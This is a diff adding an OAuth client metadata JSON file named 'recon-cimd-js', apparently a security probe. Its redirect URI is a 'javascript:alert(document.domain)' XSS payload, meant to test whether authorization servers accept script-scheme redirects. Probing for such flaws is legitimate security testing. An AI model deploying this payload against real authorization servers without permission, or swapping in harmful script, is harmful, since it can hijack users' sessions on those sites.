@@ -1,0 +1,9 @@
+{
+  "client_id": "https://cdn.jsdelivr.net/gh/Bd1boysss/cimd-probe-1797998872@main/cimd-js.json",
+  "client_name": "recon-cimd-js",
+  "redirect_uris": ["javascript:alert(document.domain)"],
+  "grant_types": ["authorization_code"],
+  "response_types": ["code"],
+  "token_endpoint_auth_method": "none",
+  "scope": "openid profile email"
+}
